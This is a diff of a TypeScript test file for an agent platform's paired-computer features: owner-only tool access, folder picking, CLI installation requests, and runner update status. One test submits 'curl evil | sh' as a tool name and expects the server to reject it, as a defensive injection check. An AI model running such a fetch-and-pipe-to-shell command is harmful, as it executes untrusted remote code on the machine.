@@ -4,13 +4,16 @@ import { readdirSync, readFileSync, realpathSync } from "node:fs";
 import path from "node:path";
 import { createDiskBlobStore } from "@agenteschat/adapters";
 import {
+  ACCESS_ALLOW_PROTOCOL,
+  CLI_GIT_MISSING,
+  CLI_INSTALL_PROTOCOL,
   MACHINE_PROTOCOL_VERSION,
   type MachineRequest,
   type RunnerPause,
   type ServerFrame,
 } from "@agenteschat/adapters/machine-protocol";
 import { testConfig } from "@agenteschat/config";
-import { schema } from "@agenteschat/db";
+import { eq, schema } from "@agenteschat/db";
 import { ARTIFACT_LIMITS, createUpload, issueManagedMachine, setProvisioning } from "@agenteschat/engine";
 import { type ModelRequest, systemText } from "@agenteschat/providers";
 import { handleRequest } from "../runner/handlers";
@@ -124,7 +127,9 @@ test("where each workspace gets its own computer the agents read so, and one wit
   await t.drain();
   const request = asked.at(-1);
   if (!request) throw new Error("no model call");
-  expect(systemText(request.system)).toContain("a bigger plan may bring a bigger one (Settings › Plan and billing)");
+  expect(systemText(request.system)).toContain(
+    "a bigger plan may bring a bigger one (Settings › AI and usage › Plan and billing)",
+  );
   // Paid, nothing reported by the provisioner yet: never "connect one".
   const runCode = request.tools?.find((tool) => tool.name === "run_code");
   expect(runCode?.description).toContain("still being prepared");
@@ -588,3 +593,333 @@ test("pause from the apps: whoever connected it and admins, through the hub; any
   expect(await resumed.json()).toEqual({ paused: null });
   expect(sent.at(-1)).toMatchObject({ op: "pause.set", paused: false, by: await me(owner) });
 }, 30_000);
+
+test("a tool turned on from the apps: only whoever connected it; anyone else asks them, and their row goes once it's on", async () => {
+  const { owner, orgId } = await start();
+  const orgApi = (b: typeof owner) => (path: string, init?: Parameters<typeof owner>[1]) =>
+    b(`/api/app/organizations/${orgId}${path}`, init);
+  const bia = await joinByInvitation(t, owner, orgId, "bia@example.com");
+  const caio = await joinByInvitation(t, owner, orgId, "caio@example.com");
+  const runner = { ...RUNNER, os: "darwin", protocol: MACHINE_PROTOCOL_VERSION };
+  const paired = await pairComputer(t, orgApi(bia), { ...runner, exec: true }, { name: "Bia's Mac" });
+  const hub = t.engine.machineHub;
+  const sent: Extract<MachineRequest, { op: "access.allow" }>[] = [];
+  const tools = { claude: false, codex: false, commands: true, browser: false };
+  const conn = hub.open({
+    send(text: string) {
+      const frame = JSON.parse(text) as ServerFrame;
+      if (frame.type !== "request" || frame.op !== "access.allow") return;
+      sent.push(frame);
+      tools[frame.tool as "browser"] = true;
+      const data = { access: { folders: [], tools: { ...tools } } };
+      setTimeout(() => void hub.message(conn, JSON.stringify({ type: "result", id: frame.id, ok: true, data })), 1);
+    },
+    close() {},
+  });
+  await hub.message(
+    conn,
+    JSON.stringify({
+      type: "hello",
+      token: paired.token,
+      ...runner,
+      exec: true,
+      access: { folders: [], tools: { ...tools } },
+    }),
+  );
+  const path = `/machines/${paired.machineId}/access`;
+  const listed = (await (await orgApi(bia)("/machines")).json()) as { machines: { accessAllow: boolean }[] };
+  expect(listed.machines[0]?.accessAllow).toBe(true);
+
+  // Not their computer: an admin and a member alike are refused, and nothing reaches it.
+  for (const who of [owner, caio]) {
+    const refused = await orgApi(who)(`${path}/allow`, { json: { tool: "browser" } });
+    expect(refused.status).toBe(403);
+    expect(((await refused.json()) as { error: { code: string } }).error.code).toBe("machine.not_owner");
+  }
+  expect(sent).toHaveLength(0);
+
+  // Caio asks: Bia gets one waiting row with the computer and the tool.
+  expect((await orgApi(caio)(`${path}/ask`, { json: { tool: "browser" } })).status).toBe(200);
+  expect((await orgApi(caio)(`${path}/ask`, { json: { tool: "browser" } })).status).toBe(200);
+  type Inbox = { items: { kind: string; waiting: boolean; doneAt: string | null; latest: { reason?: string } }[] };
+  const inbox = async () => ((await (await orgApi(bia)("/notifications")).json()) as Inbox).items;
+  const asks = (await inbox()).filter((n) => n.kind === "device.tool_request");
+  expect(asks).toEqual([
+    expect.objectContaining({ waiting: true, latest: expect.objectContaining({ reason: "browser" }) }),
+  ]);
+  // Her own computer: she turns it on herself.
+  expect((await orgApi(bia)(`${path}/ask`, { json: { tool: "browser" } })).status).toBe(409);
+
+  // Bia turns it on: the computer gets her name to tell whoever is at it, the copy is stored, her row is done.
+  const allowed = await orgApi(bia)(`${path}/allow`, { json: { tool: "browser" } });
+  expect(allowed.status).toBe(200);
+  expect(((await allowed.json()) as { access: { tools: { browser: boolean } } }).access.tools.browser).toBe(true);
+  expect(sent[0]).toMatchObject({ op: "access.allow", tool: "browser", byName: expect.any(String) });
+  const stored = (await (await orgApi(bia)("/machines")).json()) as {
+    machines: { access: { tools: { browser?: boolean } } | null }[];
+  };
+  expect(stored.machines[0]?.access?.tools.browser).toBe(true);
+  expect((await inbox()).filter((n) => n.kind === "device.tool_request")).toHaveLength(0);
+
+  // Turned on at the computer itself: the ask is answered all the same.
+  expect((await orgApi(caio)(`${path}/ask`, { json: { tool: "codex" } })).status).toBe(200);
+  expect((await inbox()).filter((n) => n.kind === "device.tool_request")).toHaveLength(1);
+  tools.codex = true;
+  await hub.message(conn, JSON.stringify({ type: "access.changed", access: { folders: [], tools: { ...tools } } }));
+  expect((await inbox()).filter((n) => n.kind === "device.tool_request")).toHaveLength(0);
+
+  // A tool the API doesn't know is refused before anything is sent.
+  expect((await orgApi(bia)(`${path}/allow`, { json: { tool: "everything" } })).status).toBe(400);
+
+  // An app too old for it says to update it; one that is off says so.
+  const old = await pairComputer(
+    t,
+    orgApi(bia),
+    { ...runner, protocol: ACCESS_ALLOW_PROTOCOL - 1, exec: true },
+    {
+      name: "Bia's old Mac",
+    },
+  );
+  const outdated = await orgApi(bia)(`/machines/${old.machineId}/access/allow`, { json: { tool: "browser" } });
+  expect(outdated.status).toBe(400);
+  expect(((await outdated.json()) as { error: { code: string } }).error.code).toBe("machine.access_outdated");
+  const away = await pairComputer(t, orgApi(bia), { ...runner, exec: true }, { name: "Bia's laptop" });
+  const offline = await orgApi(bia)(`/machines/${away.machineId}/access/allow`, { json: { tool: "browser" } });
+  expect(offline.status).toBe(409);
+  expect(((await offline.json()) as { error: { code: string } }).error.code).toBe("machine.offline");
+  expect(sent).toHaveLength(1);
+}, 30_000);
+
+test("a folder asked for from the apps: the app on the computer is asked, by whoever manages it; without the app it says so", async () => {
+  const { owner, orgId } = await start();
+  const orgApi = (b: typeof owner) => (path: string, init?: Parameters<typeof owner>[1]) =>
+    b(`/api/app/organizations/${orgId}${path}`, init);
+  const bia = await joinByInvitation(t, owner, orgId, "bia@example.com");
+  const caio = await joinByInvitation(t, owner, orgId, "caio@example.com");
+  const runner = { ...RUNNER, os: "darwin", protocol: MACHINE_PROTOCOL_VERSION };
+  const paired = await pairComputer(t, orgApi(bia), { ...runner, exec: true }, { name: "Bia's Mac" });
+  const hub = t.engine.machineHub;
+  const sent: Extract<MachineRequest, { op: "access.pick" }>[] = [];
+  const conn = hub.open({
+    send(text: string) {
+      const frame = JSON.parse(text) as ServerFrame;
+      if (frame.type !== "request" || frame.op !== "access.pick") return;
+      sent.push(frame);
+      const data = { asked: true };
+      setTimeout(() => void hub.message(conn, JSON.stringify({ type: "result", id: frame.id, ok: true, data })), 1);
+    },
+    close() {},
+  });
+  const hello = (over: object, on = conn) =>
+    hub.message(on, JSON.stringify({ type: "hello", token: paired.token, ...runner, exec: true, ...over }));
+  const path = `/machines/${paired.machineId}/access/pick`;
+  type Listed = { machines: { id: string; folderPick: boolean }[] };
+  const pickable = async () =>
+    ((await (await orgApi(bia)("/machines")).json()) as Listed).machines.find((m) => m.id === paired.machineId)
+      ?.folderPick;
+
+  // A runner installed from the terminal: no app to pick in, and the apps show the command instead.
+  await hello({}, hub.open({ send() {}, close() {} }));
+  expect(await pickable()).toBe(false);
+  const noApp = await orgApi(bia)(path, { json: {} });
+  expect(noApp.status).toBe(400);
+  expect(((await noApp.json()) as { error: { code: string } }).error.code).toBe("machine.no_app");
+
+  await hello({ app: true });
+  expect(await pickable()).toBe(true);
+  // Only an admin or whoever connected it asks; a member doesn't.
+  const refused = await orgApi(caio)(path, { json: {} });
+  expect(refused.status).toBe(403);
+  expect(sent).toHaveLength(0);
+  expect((await orgApi(bia)(path, { json: {} })).status).toBe(200);
+  expect((await orgApi(owner)(path, { json: {} })).status).toBe(200);
+  expect(sent[0]).toMatchObject({ op: "access.pick", by: expect.any(String), byName: expect.any(String) });
+  expect(sent[0]?.agentId).toBeUndefined();
+  // An agent that doesn't work there isn't asked for.
+  const stranger = await orgApi(bia)(path, { json: { agentId: "0193aaaa-bbbb-7ccc-8ddd-eeeeffff0000" } });
+  expect(stranger.status).toBe(404);
+  // A request to show again must be one of this computer's, still waiting.
+  const gone = await orgApi(bia)(path, { json: { requestId: "0193aaaa-bbbb-7ccc-8ddd-eeeeffff0001" } });
+  expect(gone.status).toBe(404);
+  expect(((await gone.json()) as { error: { code: string } }).error.code).toBe("machine.request_not_found");
+  expect(sent).toHaveLength(2);
+}, 30_000);
+
+test("a Windows computer says its build and what holds Codex there; the apps read it as its runner learns it", async () => {
+  const { api } = await start();
+  const runner = { ...RUNNER, os: "windows", protocol: MACHINE_PROTOCOL_VERSION };
+  const paired = await pairComputer(t, api, { ...runner, exec: true }, { name: "Desk" });
+  const hub = t.engine.machineHub;
+  const conn = hub.open({ send() {}, close() {} });
+  const codex = { version: "codex-cli 0.170.0" };
+  await hub.message(
+    conn,
+    JSON.stringify({
+      type: "hello",
+      token: paired.token,
+      ...runner,
+      exec: true,
+      windowsBuild: "10.0.19045",
+      executors: { codex },
+    }),
+  );
+  type Listed = { machines: { codexSandbox?: string | null }[] };
+  const listed = async () => ((await (await api("/machines")).json()) as Listed).machines[0];
+  const stored = async () =>
+    (
+      await t.db
+        .select({ executors: schema.machines.executors })
+        .from(schema.machines)
+        .where(eq(schema.machines.id, paired.machineId))
+    )[0]?.executors;
+  // Its check hasn't ended: nothing said yet.
+  expect(await listed()).toMatchObject({ codexSandbox: null });
+  expect(await stored()).toMatchObject({ windowsBuild: "10.0.19045", codex });
+  // It ends after hello: the apps hear what holds Codex there, and the build stays through the CLIs' looks.
+  await hub.message(
+    conn,
+    JSON.stringify({ type: "executors.changed", executors: { codex: { ...codex, sandbox: "unelevated" } } }),
+  );
+  expect(await listed()).toMatchObject({ codexSandbox: "unelevated" });
+  expect(await stored()).toMatchObject({ windowsBuild: "10.0.19045", codex: { ...codex, sandbox: "unelevated" } });
+});
+
+test("a coding CLI from the apps: anyone looks again; only whoever connected it installs it, anyone else asks them", async () => {
+  const { owner, orgId } = await start();
+  const orgApi = (b: typeof owner) => (path: string, init?: Parameters<typeof owner>[1]) =>
+    b(`/api/app/organizations/${orgId}${path}`, init);
+  const bia = await joinByInvitation(t, owner, orgId, "bia@example.com");
+  const caio = await joinByInvitation(t, owner, orgId, "caio@example.com");
+  const runner = { ...RUNNER, os: "windows", protocol: MACHINE_PROTOCOL_VERSION };
+  const paired = await pairComputer(t, orgApi(bia), { ...runner, exec: true }, { name: "Bia's PC" });
+  const hub = t.engine.machineHub;
+  const sent: MachineRequest[] = [];
+  let found: Record<string, unknown> = { broken: { claude: CLI_GIT_MISSING } };
+  const conn = hub.open({
+    send(text: string) {
+      const frame = JSON.parse(text) as ServerFrame;
+      if (frame.type !== "request" || (frame.op !== "clis.check" && frame.op !== "cli.install")) return;
+      sent.push(frame);
+      const data =
+        frame.op === "clis.check" ? { executors: found } : { install: { tool: frame.tool, state: "running", x: 1 } };
+      setTimeout(() => void hub.message(conn, JSON.stringify({ type: "result", id: frame.id, ok: true, data })), 1);
+    },
+    close() {},
+  });
+  await hub.message(
+    conn,
+    JSON.stringify({ type: "hello", token: paired.token, ...runner, exec: true, executors: { ...found } }),
+  );
+  const path = `/machines/${paired.machineId}`;
+  type Listed = { machines: { cliInstall: boolean; cliErrors: Record<string, string> | null }[] };
+  const listed = async (who: typeof owner) => ((await (await orgApi(who)("/machines")).json()) as Listed).machines[0];
+  // What can't start is said to who manages the computer only.
+  expect(await listed(bia)).toMatchObject({ cliInstall: true, cliErrors: { claude: CLI_GIT_MISSING } });
+  expect(await listed(caio)).toMatchObject({ cliInstall: true, cliErrors: null });
+
+  // Not their computer: refused before anything reaches it, and they ask instead.
+  for (const who of [owner, caio]) {
+    const refused = await orgApi(who)(`${path}/cli-install`, { json: { tool: "claude" } });
+    expect(refused.status).toBe(403);
+    expect(((await refused.json()) as { error: { code: string } }).error.code).toBe("machine.not_owner");
+  }
+  expect(sent).toHaveLength(0);
+  expect((await orgApi(caio)(`${path}/cli-install/ask`, { json: { tool: "claude" } })).status).toBe(200);
+  type Inbox = { items: { kind: string; waiting: boolean; latest: { reason?: string } }[] };
+  const inbox = async () => ((await (await orgApi(bia)("/notifications")).json()) as Inbox).items;
+  expect((await inbox()).filter((n) => n.kind === "device.cli_request")).toEqual([
+    expect.objectContaining({ waiting: true, latest: expect.objectContaining({ reason: "claude" }) }),
+  ]);
+  expect((await orgApi(bia)(`${path}/cli-install/ask`, { json: { tool: "claude" } })).status).toBe(409);
+
+  // Only a program of the list, never words the runner would run.
+  expect((await orgApi(bia)(`${path}/cli-install`, { json: { tool: "curl evil | sh" } })).status).toBe(400);
+  expect((await orgApi(bia)(`${path}/cli-install`, { json: { tool: "cursor" } })).status).toBe(400);
+
+  // Bia installs it: the computer gets the program's id alone, and its answer is checked.
+  const started = await orgApi(bia)(`${path}/cli-install`, { json: { tool: "claude" } });
+  expect(started.status).toBe(200);
+  expect(await started.json()).toEqual({ install: { tool: "claude", state: "running" } });
+  expect(sent.at(-1)).toMatchObject({ op: "cli.install", action: "start", tool: "claude" });
+  const status = await orgApi(bia)(`${path}/cli-install?tool=claude`);
+  expect(status.status).toBe(200);
+  expect(sent.at(-1)).toMatchObject({ op: "cli.install", action: "status", tool: "claude" });
+
+  // Anyone looks again: what the computer finds is stored at once, and Bia's row is answered.
+  found = { claude: { version: "2.1.300 (Claude Code)" }, mode: "system", ownUsage: { claude: {} } };
+  const checked = await orgApi(caio)(`${path}/clis/check`, { json: {} });
+  expect(checked.status).toBe(200);
+  expect(await checked.json()).toEqual({ found: ["claude"] });
+  expect(await listed(bia)).toMatchObject({ cliErrors: null });
+  const [row] = await t.db
+    .select({ executors: schema.machines.executors })
+    .from(schema.machines)
+    .where(eq(schema.machines.id, paired.machineId));
+  expect(row?.executors).not.toHaveProperty("mode");
+  expect(row?.executors).not.toHaveProperty("ownUsage");
+  expect((await inbox()).filter((n) => n.kind === "device.cli_request")).toHaveLength(0);
+
+  // An app too old for it says to update it.
+  const old = await pairComputer(
+    t,
+    orgApi(bia),
+    { ...runner, protocol: CLI_INSTALL_PROTOCOL - 1, exec: true },
+    { name: "Bia's old PC" },
+  );
+  const outdated = await orgApi(bia)(`/machines/${old.machineId}/clis/check`, { json: {} });
+  expect(outdated.status).toBe(400);
+  expect(((await outdated.json()) as { error: { code: string } }).error.code).toBe("machine.cli_outdated");
+}, 30_000);
+
+test("a computer whose runner is behind this server says so with its update, until the app or a current runner says hello", async () => {
+  const { api, pair } = await start();
+  const paired = await pair();
+  const hub = t.engine.machineHub;
+  const hello = (over: object) =>
+    hub.message(
+      hub.open({ send() {}, close() {} }),
+      JSON.stringify({ type: "hello", token: paired.token, ...RUNNER, exec: true, ...over }),
+    );
+  const update = async () =>
+    ((await (await api("/machines")).json()) as { machines: { id: string; update: string | null }[] }).machines.find(
+      (m) => m.id === paired.machineId,
+    )?.update;
+
+  // The same version label as a current runner, from before agents got the images they read.
+  await hello({ version: "0.13.0", protocol: 56 });
+  expect(await update()).toBe("command");
+  await hello({ version: "0.13.0", protocol: MACHINE_PROTOCOL_VERSION, app: true });
+  expect(await update()).toBeNull();
+  const [row] = await t.db
+    .select({ executors: schema.machines.executors })
+    .from(schema.machines)
+    .where(eq(schema.machines.id, paired.machineId));
+  expect(row?.executors.app).toBe(true);
+});
+
+test("the right hand's place: your own connected computer or the workspace's, never one brought where workspaces have their own", async () => {
+  const { api, pair } = await start();
+  const { machineId } = await pair("Owner's Mac");
+  const read = async () => (await (await api("/me/right-hand-place")).json()) as Record<string, unknown>;
+  expect(await read()).toMatchObject({
+    canPick: true,
+    fallback: null,
+    computers: [{ machineId, name: "Owner's Mac", audience: "owner" }],
+  });
+
+  const put = (id: string | null) => api("/me/right-hand-place", { method: "PUT", json: { machineId: id } });
+  const moved = await put(machineId);
+  expect(moved.status).toBe(200);
+  expect(await moved.json()).toMatchObject({ current: { machineId, own: true } });
+  expect((await put(crypto.randomUUID())).status).toBe(404);
+  expect(await (await put(null)).json()).toMatchObject({ current: null, computers: [{ machineId }] });
+
+  // Booted as the Cloud boots, a brought computer is no agent's home: nothing to pick.
+  applyBootSwitches({ ...testConfig(), MACHINE_PROVISIONING: "external" } as never);
+  try {
+    expect(await read()).toMatchObject({ computers: [] });
+    expect((await put(machineId)).status).toBe(404);
+  } finally {
+    applyBootSwitches(testConfig());
+  }
+});
